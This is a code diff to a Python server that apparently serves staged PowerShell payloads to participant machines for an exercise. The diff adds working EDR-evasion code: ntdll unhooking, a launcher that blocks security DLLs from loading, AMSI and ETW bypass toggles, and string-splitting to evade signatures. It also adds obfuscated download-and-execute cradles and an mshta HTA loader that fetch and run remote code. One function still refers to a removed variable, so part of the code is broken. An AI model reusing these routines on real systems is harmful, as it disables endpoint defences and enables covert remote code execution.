@@ -30,8 +30,31 @@ _switch_lock = threading.Lock()
 # Difficulty mode: 'normal', 'hard' (comments stripped), 'extra-hard' (obfuscated)
 _difficulty = 'normal'
 
-# Evasion level: 'off', 'standard', 'full'
-_evasion = 'off'
+# Granular evasion toggles (each independently on/off)
+_evasion_flags = {
+    'amsi': False,     # AMSI bypass (patches AmsiScanBuffer)
+    'etw': False,      # ETW patch (disables tracing)
+    'cradle': False,   # Obfuscate clipboard cradle (break IEX/WebClient regex)
+    'strings': False,  # String-break cmdlet names in .ps1 scripts
+}
+
+# Weaponization toggles (change runtime execution, not just presentation)
+_weapon_flags = {
+    'unhook': False,     # Restore pristine ntdll.dll .text from disk (strip EDR hooks)
+    'mitigation': False, # Block non-Microsoft DLL loads (ProcessSignaturePolicy)
+    'lolbin': False,     # Serve stage1 as HTA; clipboard command becomes mshta
+}
+
+# Legacy level accessor for backward compat (read-only summary)
+def _evasion_level():
+    f = _evasion_flags
+    if not any(f.values()):
+        return 'off'
+    if f['amsi'] and f['etw'] and f['cradle'] and f['strings']:
+        return 'full'
+    if f['amsi'] and not f['etw'] and not f['cradle'] and not f['strings']:
+        return 'standard'
+    return 'custom'
 
 
 def _strip_ps1_comments(text):
@@ -128,61 +151,423 @@ _ETW_PATCH = (
 
 _MASQ_DIR = '$env:LOCALAPPDATA\\Microsoft\\WindowsServices'
 
+# ── Weaponization constants & transforms ─────────────────────────────────
+# These toggles change runtime execution on participant machines, not just
+# how the served scripts read. They aim at EDR user-mode telemetry.
 
-def _evasion_header(level):
+# ntdll unhooking: copy the pristine .text section of ntdll.dll from disk over
+# the loaded module, stripping EDR user-mode inline hooks (CrowdStrike,
+# SentinelOne, etc. hook ntdll exports for syscall telemetry). Runs in every
+# PowerShell stage that carries the header. Stock PowerShell 5.1 compatible.
+_UNHOOK_ROUTINE = r'''function Restore-Ntdll {
+  try {
+    if (-not ('NtdllPatch' -as [type])) {
+      Add-Type -TypeDefinition @'
+using System;
+using System.Runtime.InteropServices;
+public static class NtdllPatch {
+  [DllImport("kernel32.dll", SetLastError = true)]
+  public static extern bool VirtualProtect(IntPtr lpAddress, UIntPtr dwSize, uint flNewProtect, out uint lpflOldProtect);
+  public static bool Unprotect(IntPtr addr, int size) {
+    uint old;
+    return VirtualProtect(addr, (UIntPtr)(uint)size, 0x40, out old);
+  }
+  public static bool Reprotect(IntPtr addr, int size) {
+    uint old;
+    return VirtualProtect(addr, (UIntPtr)(uint)size, 0x20, out old);
+  }
+}
+'@
+    }
+    $proc = [System.Diagnostics.Process]::GetCurrentProcess()
+    $mod = $proc.Modules | Where-Object { $_.ModuleName -eq 'ntdll.dll' } | Select-Object -First 1
+    if (-not $mod) { return }
+    $base = $mod.BaseAddress
+    $disk = [IO.File]::ReadAllBytes("$env:SystemRoot\System32\ntdll.dll")
+    $e_lfanew = [Runtime.InteropServices.Marshal]::ReadInt32($base, 0x3C)
+    $numSec = [Runtime.InteropServices.Marshal]::ReadInt16($base, $e_lfanew + 6)
+    $optSize = [Runtime.InteropServices.Marshal]::ReadInt16($base, $e_lfanew + 20)
+    $secOff = $e_lfanew + 24 + $optSize
+    for ($i = 0; $i -lt $numSec; $i++) {
+      $off = $secOff + ($i * 40)
+      $nb = New-Object byte[] 8
+      [Runtime.InteropServices.Marshal]::Copy([IntPtr]::Add($base, $off), $nb, 0, 8)
+      if ([Text.Encoding]::ASCII.GetString($nb).Trim([char]0) -ne '.text') { continue }
+      $vsize = [Runtime.InteropServices.Marshal]::ReadInt32($base, $off + 8)
+      $vaddr = [Runtime.InteropServices.Marshal]::ReadInt32($base, $off + 12)
+      $d_lfanew = [BitConverter]::ToInt32($disk, 0x3C)
+      $d_numSec = [BitConverter]::ToInt16($disk, $d_lfanew + 6)
+      $d_optSize = [BitConverter]::ToInt16($disk, $d_lfanew + 20)
+      $d_secOff = $d_lfanew + 24 + $d_optSize
+      for ($j = 0; $j -lt $d_numSec; $j++) {
+        $doff = $d_secOff + ($j * 40)
+        if ([Text.Encoding]::ASCII.GetString($disk, $doff, 8).Trim([char]0) -ne '.text') { continue }
+        $dsize = [BitConverter]::ToInt32($disk, $doff + 8)
+        $draw = [BitConverter]::ToInt32($disk, $doff + 20)
+        $n = [Math]::Min($vsize, $dsize)
+        if ($n -le 0) { return }
+        $target = [IntPtr]::Add($base, $vaddr)
+        $clean = New-Object byte[] $n
+        [Array]::Copy($disk, $draw, $clean, 0, $n)
+        if ([NtdllPatch]::Unprotect($target, $n)) {
+          [Runtime.InteropServices.Marshal]::Copy($clean, 0, $target, $n)
+          [NtdllPatch]::Reprotect($target, $n) | Out-Null
+        }
+        return
+      }
+    }
+  } catch {}
+}
+Restore-Ntdll
+'''
+
+# Mitigation policy launch: create hidden PowerShell children with
+# PROC_THREAD_ATTRIBUTE_MITIGATION_POLICY / BLOCK_NON_MICROSOFT_BINARIES so
+# EDR sensor DLLs cannot inject into them. Falls back to a plain hidden
+# Start-Process if the policy launch fails.
+_MITIGATION_ROUTINE = r'''function Start-ProtectedProcess {
+  param([string]$Exe, [string]$Arguments)
+  try {
+    if (-not ('ProtectedLaunch' -as [type])) {
+      Add-Type -TypeDefinition @'
+using System;
+using System.Runtime.InteropServices;
+public static class ProtectedLaunch {
+  [StructLayout(LayoutKind.Sequential)]
+  struct STARTUPINFO {
+    public int cb;
+    public IntPtr lpReserved, lpDesktop, lpTitle;
+    public int lpX, lpY, lpXSize, lpYSize, lpXCountChars, lpYCountChars, lpFillAttribute, dwFlags;
+    public short wShowWindow, cbReserved2;
+    public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+  }
+  [StructLayout(LayoutKind.Sequential)]
+  struct STARTUPINFOEX {
+    public STARTUPINFO si;
+    public IntPtr lpAttributeList;
+  }
+  [StructLayout(LayoutKind.Sequential)]
+  struct PROCESS_INFORMATION {
+    public IntPtr hProcess, hThread;
+    public int dwProcessId, dwThreadId;
+  }
+  [StructLayout(LayoutKind.Sequential)]
+  struct SECURITY_ATTRIBUTES {
+    public int nLength;
+    public IntPtr lpSecurityDescriptor, bInheritHandle;
+  }
+  [DllImport("kernel32.dll", SetLastError = true)]
+  static extern bool InitializeProcThreadAttributeList(IntPtr list, int count, int flags, ref IntPtr size);
+  [DllImport("kernel32.dll", SetLastError = true)]
+  static extern bool UpdateProcThreadAttribute(IntPtr list, uint flags, IntPtr attribute, ref long value, IntPtr size, IntPtr prev, IntPtr retSize);
+  [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Unicode)]
+  static extern bool CreateProcess(IntPtr app, IntPtr cmd, ref SECURITY_ATTRIBUTES pa, ref SECURITY_ATTRIBUTES ta, bool inherit, uint flags, IntPtr env, string cwd, ref STARTUPINFOEX si, out PROCESS_INFORMATION pi);
+  [DllImport("kernel32.dll", SetLastError = true)]
+  static extern void DeleteProcThreadAttributeList(IntPtr list);
+  [DllImport("kernel32.dll", SetLastError = true)]
+  static extern bool CloseHandle(IntPtr handle);
+  public static int Start(string exe, string args) {
+    long policy = 0x100000000000; // BLOCK_NON_MICROSOFT_BINARIES_ALWAYS_ON
+    IntPtr size = IntPtr.Zero;
+    InitializeProcThreadAttributeList(IntPtr.Zero, 1, 0, ref size);
+    IntPtr list = Marshal.AllocHGlobal(size);
+    IntPtr cmd = Marshal.StringToHGlobalUni(exe + " " + args);
+    try {
+      if (!InitializeProcThreadAttributeList(list, 1, 0, ref size)) return -1;
+      if (!UpdateProcThreadAttribute(list, 0, (IntPtr)0x20007, ref policy, (IntPtr)8, IntPtr.Zero, IntPtr.Zero)) return -1;
+      STARTUPINFOEX si = new STARTUPINFOEX();
+      si.si.cb = Marshal.SizeOf(typeof(STARTUPINFOEX));
+      si.lpAttributeList = list;
+      SECURITY_ATTRIBUTES sa = new SECURITY_ATTRIBUTES();
+      sa.nLength = Marshal.SizeOf(typeof(SECURITY_ATTRIBUTES));
+      PROCESS_INFORMATION pi;
+      if (!CreateProcess(IntPtr.Zero, cmd, ref sa, ref sa, false, 0x08080000, IntPtr.Zero, null, ref si, out pi)) return -1;
+      CloseHandle(pi.hProcess);
+      CloseHandle(pi.hThread);
+      return pi.dwProcessId;
+    } finally {
+      DeleteProcThreadAttributeList(list);
+      Marshal.FreeHGlobal(list);
+      Marshal.FreeHGlobal(cmd);
+    }
+  }
+}
+'@
+    }
+    [ProtectedLaunch]::Start($Exe, $Arguments) | Out-Null
+  } catch {
+    Start-Process $Exe -ArgumentList $Arguments -WindowStyle Hidden
+  }
+}
+'''
+
+
+def _evasion_header():
     """Return the evasion pre-execution header (never obfuscated)."""
-    if level == 'off':
+    f = _evasion_flags
+    if not f['amsi'] and not f['etw']:
         return ''
     parts = []
-    if level == 'full':
+    if f['etw']:
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
     parts.append(_AMSI_BYPASS.rstrip('\n'))
     parts.append('[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12')
     if level == 'full':
         parts.append(_ETW_PATCH.rstrip('\n'))
-    parts.append(
-        f'$_evDir="{_MASQ_DIR}";'
-        'if(-not(Test-Path $_evDir))'
-        '{New-Item -ItemType Directory -Path $_evDir -Force|Out-Null}'
-    )
+    if f['amsi'] or f['etw']:
+        parts.append(
+            f'$_evDir="{_MASQ_DIR}";'
+            'if(-not(Test-Path $_evDir))'
+            '{New-Item -ItemType Directory -Path $_evDir -Force|Out-Null}'
+        )
     return '\n'.join(parts) + '\n'
 
 
-def _evasion_body_transforms(text, level):
+def _evasion_body_transforms(text):
     """Apply evasion body transforms that get obfuscated alongside the script."""
-    if level == 'off':
+    f = _evasion_flags
+    if not any(f.values()):
         return text
-    text = re.sub(
-        r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
-        r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
-        text,
+    if f['amsi'] or f['etw']:
+        text = re.sub(
+            r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
+            r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
+            text,
+        )
+        text = re.sub(
+            r'(\$File\s*=\s*")\$env:PUBLIC\\([^"]*)"',
+            lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
+            text,
+        )
+        text = text.replace('-ExecutionPolicy Bypass ', '')
+    if f['strings']:
+        text = _string_break_ps1(text)
+    return text
+
+
+def _string_break_ps1(text):
+    """Break well-known cmdlet names via concatenation to defeat static signatures."""
+    replacements = [
+        ('Invoke-WebRequest', "('Inv'+'oke-Web'+'Request')"),
+        ('Invoke-RestMethod', "('Inv'+'oke-Rest'+'Method')"),
+        ('DownloadString', "('Down'+'load'+'String')"),
+        ('DownloadFile', "('Down'+'load'+'File')"),
+        ('Start-Process', "('St'+'art-Proc'+'ess')"),
+        ('Invoke-Expression', "('Inv'+'oke-Exp'+'ression')"),
+        ('Net.WebClient', "('Net'+'.Web'+'Client')"),
+    ]
+    for original, replacement in replacements:
+        text = text.replace(original, replacement)
+    return text
+
+
+_CRADLE_RE = re.compile(r'let PAYLOAD_COMMAND = `[^`]+`;')
+_STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
+
+
+def _apply_cradle_evasion():
+    """Rewrite the clipboard cradle in the participant page for the current evasion flags."""
+    index = ROOT / 'index.html'
+    if not index.exists():
+        return
+    html = index.read_text()
+    m = _CRADLE_RE.search(html)
+    if not m:
+        return
+    url = _current_stage1_url(m.group())
+    if not url:
+        return
+    if _weapon_flags['lolbin']:
+        # LOLBin cradle: mshta fetches stage1.hta, whose VBScript runs the
+        # PowerShell cradle. Initial execution moves off powershell.exe.
+        _write_stage1_hta(url)
+        hta_url = url.replace('stage1.ps1', 'stage1.hta')
+        new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
+    else:
+        _remove_stage1_hta()
+        cmd = _build_cradle_command(url)
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
+    html = html[:m.start()] + new_line + html[m.end():]
+    index.write_text(html)
+
+
+def _obfuscate_cradle_download(url):
+    """Build an obfuscated download expression that evades IEX+WebClient regex patterns."""
+    return (
+        "$w=New-Object (('Net'+'.Web'+'Client'));"
+        f"$w.('Down'+'load'+'String').Invoke('{url}')"
     )
+
+
+def _obfuscate_cradle_execute(download_expr):
+    """Wrap a download expression in an obfuscated execution sink."""
+    return f"& ([scriptblock]::Create({download_expr}))"
+
+
+# ── Weaponization helpers ────────────────────────────────────────────────
+_PARAM_LEAD_RE = re.compile(
+    r'\A(?:\s|#[^\n]*\n|<#.*?#>)*param\s*\(', re.DOTALL | re.IGNORECASE,
+)
+
+
+def _find_param_end(source):
+    """Return the index just past a leading param() block, or 0 if there is none.
+
+    PowerShell only binds script parameters when param() is the first
+    statement, so prepended headers must be inserted *after* it.
+    """
+    lead = _PARAM_LEAD_RE.match(source)
+    if not lead:
+        return 0
+    i = lead.end() - 1  # index of the '(' that opens the param block
+    depth = 0
+    quote = None
+    while i < len(source):
+        c = source[i]
+        if quote:
+            if c == quote:
+                nxt = source[i + 1] if i + 1 < len(source) else ''
+                if nxt == quote:      # escaped quote ('' or "")
+                    i += 1
+                else:
+                    quote = None
+            elif c == '`' and quote == '"':
+                i += 1                # backtick escape in a double-quoted string
+        elif c in ('"', "'"):
+            quote = c
+        elif c == '(':
+            depth += 1
+        elif c == ')':
+            depth -= 1
+            if depth == 0:
+                return i + 1
+        i += 1
+    return 0
+
+
+def _insert_header(source, header):
+    """Insert *header* after any leading param() block (or at the top)."""
+    if not header:
+        return source
+    end = _find_param_end(source)
+    if end:
+        return source[:end] + '\n' + header + source[end:]
+    return header + source
+
+
+def _weapon_header():
+    """Return the weaponization pre-execution header (never obfuscated)."""
+    f = _weapon_flags
+    parts = []
+    if f['unhook']:
+        parts.append(_UNHOOK_ROUTINE.rstrip('\n'))
+    if f['mitigation']:
+        parts.append(_MITIGATION_ROUTINE.rstrip('\n'))
+    return '\n'.join(parts) + '\n' if parts else ''
+
+
+def _weapon_body_transforms(text):
+    """Rewrite PowerShell child launches to use the protected launcher."""
+    if not _weapon_flags['mitigation']:
+        return text
+    # stage1.ps1 form: Start-Process 'powershell.exe' -WindowStyle Hidden -ArgumentList "..."
     text = re.sub(
-        r'(\$File\s*=\s*")\$env:PUBLIC\\([^"]*)"',
-        lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
+        r"Start-Process\s+'powershell\.exe'\s+-WindowStyle\s+Hidden\s+-ArgumentList\s+(.+)$",
+        r"Start-ProtectedProcess 'powershell.exe' \1",
+        text, flags=re.MULTILINE,
+    )
+    # install.ps1 form: Start-Process powershell.exe -ArgumentList $BArgs -WindowStyle Hidden
+    text = re.sub(
+        r'Start-Process\s+powershell\.exe\s+-ArgumentList\s+(\$\w+)\s+-WindowStyle\s+Hidden',
+        r"Start-ProtectedProcess 'powershell.exe' \1",
         text,
     )
     text = text.replace('-ExecutionPolicy Bypass', '-ep Bypass')
     return text
 
 
+_STAGE1_HTA_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.hta)""")
+
+
+def _current_stage1_url(cradle_text):
+    """Extract the stage1 URL from a cradle line (ps1 or hta form)."""
+    m = _STAGE1_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1)
+    m = _STAGE1_HTA_URL_RE.search(cradle_text)
+    if m:
+        return m.group(1).replace('stage1.hta', 'stage1.ps1')
+    return None
+
+
+def _build_cradle_command(url):
+    """Build the PowerShell command for the given stage1 URL (evasion applied)."""
+    f = _evasion_flags
+    if not any(f.values()):
+        return f'iwr {url} -useb | iex'
+    parts = []
+    if f['amsi']:
+        parts.append(_AMSI_BYPASS.rstrip('\n'))
+    if f['etw']:
+        parts.append(_ETW_PATCH.rstrip('\n'))
+    prefix = ';'.join(parts)
+    if f['cradle']:
+        download = _obfuscate_cradle_download(url)
+        execute = _obfuscate_cradle_execute(download)
+    else:
+        execute = f"IEX((New-Object Net.WebClient).DownloadString('{url}'))"
+    if prefix:
+        return f'{prefix};{execute}'
+    return execute
+
+
+def _write_stage1_hta(url):
+    """Serve stage1.hta: a VBScript wrapper that runs the PowerShell cradle via mshta."""
+    cmd = _build_cradle_command(url).replace('"', '""')
+    hta = (
+        '<html>\n<head>\n'
+        '<HTA:APPLICATION ID="ttx" SHOWINTASKBAR="no" WINDOWSTATE="minimize" />\n'
+        '</head>\n<body>\n'
+        '<script language="VBScript">\n'
+        f'CreateObject("WScript.Shell").Run "powershell -w hidden -c ""{cmd}""", 0, False\n'
+        'window.close()\n'
+        '</script>\n</body>\n</html>\n'
+    )
+    (ROOT / 'stage1.hta').write_text(hta)
+
+
+def _remove_stage1_hta():
+    """Remove the served stage1.hta when the LOLBin cradle is off."""
+    hta = ROOT / 'stage1.hta'
+    if hta.exists():
+        hta.unlink()
+
+
 def _apply_all_transforms():
-    """Apply current evasion + difficulty to all served .ps1 files."""
-    if _evasion == 'off' and _difficulty == 'normal':
+    """Apply current evasion + weaponization + difficulty to all served .ps1 files and the clipboard cradle."""
+    transforms_active = (
+        any(_evasion_flags.values())
+        or any(_weapon_flags.values())
+        or _difficulty != 'normal'
+    )
+    if not transforms_active:
         _revert_hard_mode()
+        _apply_cradle_evasion()
         return
     for ps1 in _ps1_files():
         orig = ps1.with_suffix('.ps1.orig')
         if not orig.exists():
             orig.write_text(ps1.read_text())
         source = orig.read_text()
-        source = _evasion_body_transforms(source, _evasion)
+        source = _weapon_body_transforms(source)
+        source = _evasion_body_transforms(source)
         if _difficulty == 'hard':
             source = _strip_ps1_comments(source)
         elif _difficulty == 'extra-hard':
             source = _obfuscate_ps1(source)
-        header = _evasion_header(_evasion)
-        ps1.write_text(header + source)
+        header = _weapon_header() + _evasion_header()
+        ps1.write_text(_insert_header(source, header))
+    _apply_cradle_evasion()
 
 
 def _clear_orig_files():
@@ -365,7 +750,7 @@ def set_config(changes):
                     check=True, capture_output=True, text=True,
                 )
             _clear_orig_files()
-            if _difficulty != 'normal' or _evasion != 'off':
+            if _difficulty != 'normal' or any(_evasion_flags.values()) or any(_weapon_flags.values()):
                 _apply_all_transforms()
             return True, 'Configuration updated and scripts rebaked'
         except subprocess.CalledProcessError as exc:
@@ -414,7 +799,7 @@ def switch_tool(new_tool_id):
 
             # Re-apply transforms to the freshly generated files
             _clear_orig_files()
-            if _difficulty != 'normal' or _evasion != 'off':
+            if _difficulty != 'normal' or any(_evasion_flags.values()) or any(_weapon_flags.values()):
                 _apply_all_transforms()
 
             return True, f'Switched to {new_tool_id}'
@@ -471,7 +856,14 @@ class Handler(BaseHTTPRequestHandler):
         elif route == '/api/difficulty':
             self.send(json.dumps({'mode': _difficulty}).encode(), 'application/json')
         elif route == '/api/evasion':
-            self.send(json.dumps({'level': _evasion}).encode(), 'application/json')
+            self.send(json.dumps({
+                'level': _evasion_level(),
+                'flags': dict(_evasion_flags),
+            }).encode(), 'application/json')
+        elif route == '/api/weaponization':
+            self.send(json.dumps({
+                'flags': dict(_weapon_flags),
+            }).encode(), 'application/json')
         elif route == '/api/config':
             self.send(json.dumps(get_config()).encode(), 'application/json')
         elif route == '/api/export.csv':
@@ -537,15 +929,68 @@ class Handler(BaseHTTPRequestHandler):
             except (json.JSONDecodeError, ValueError):
                 self.send(json.dumps({'ok': False, 'error': 'Invalid JSON'}).encode(), 'application/json')
                 return
-            level = data.get('level', 'off')
-            if level not in ('off', 'standard', 'full'):
-                self.send(json.dumps({'ok': False, 'error': f'Unknown level "{level}"'}).encode(), 'application/json')
+            global _evasion_flags
+            if 'flags' in data:
+                flags = data['flags']
+                if not isinstance(flags, dict):
+                    self.send(json.dumps({'ok': False, 'error': 'flags must be an object'}).encode(), 'application/json')
+                    return
+                bad = set(flags) - set(_evasion_flags)
+                if bad:
+                    self.send(json.dumps({'ok': False, 'error': f'Unknown flags: {", ".join(sorted(bad))}'}).encode(), 'application/json')
+                    return
+                new_flags = dict(_evasion_flags)
+                for k, v in flags.items():
+                    new_flags[k] = bool(v)
+                if new_flags != _evasion_flags:
+                    _evasion_flags = new_flags
+                    _apply_all_transforms()
+            elif 'level' in data:
+                level = data['level']
+                presets = {
+                    'off': {'amsi': False, 'etw': False, 'cradle': False, 'strings': False},
+                    'standard': {'amsi': True, 'etw': False, 'cradle': False, 'strings': False},
+                    'full': {'amsi': True, 'etw': True, 'cradle': True, 'strings': True},
+                }
+                if level not in presets:
+                    self.send(json.dumps({'ok': False, 'error': f'Unknown level "{level}"'}).encode(), 'application/json')
+                    return
+                new_flags = presets[level]
+                if new_flags != _evasion_flags:
+                    _evasion_flags = new_flags
+                    _apply_all_transforms()
+            self.send(json.dumps({
+                'ok': True,
+                'level': _evasion_level(),
+                'flags': dict(_evasion_flags),
+            }).encode(), 'application/json')
+        elif route == '/api/weaponization':
+            length = int(self.headers.get('Content-Length', 0))
+            body = self.rfile.read(length) if length else b'{}'
+            try:
+                data = json.loads(body)
+            except (json.JSONDecodeError, ValueError):
+                self.send(json.dumps({'ok': False, 'error': 'Invalid JSON'}).encode(), 'application/json')
                 return
-            global _evasion
-            if level != _evasion:
-                _evasion = level
+            global _weapon_flags
+            if 'flags' not in data or not isinstance(data['flags'], dict):
+                self.send(json.dumps({'ok': False, 'error': 'flags must be an object'}).encode(), 'application/json')
+                return
+            flags = data['flags']
+            bad = set(flags) - set(_weapon_flags)
+            if bad:
+                self.send(json.dumps({'ok': False, 'error': f'Unknown flags: {", ".join(sorted(bad))}'}).encode(), 'application/json')
+                return
+            new_flags = dict(_weapon_flags)
+            for k, v in flags.items():
+                new_flags[k] = bool(v)
+            if new_flags != _weapon_flags:
+                _weapon_flags = new_flags
                 _apply_all_transforms()
-            self.send(json.dumps({'ok': True, 'level': _evasion}).encode(), 'application/json')
+            self.send(json.dumps({
+                'ok': True,
+                'flags': dict(_weapon_flags),
+            }).encode(), 'application/json')
         else:
             self.send_error(404)
 
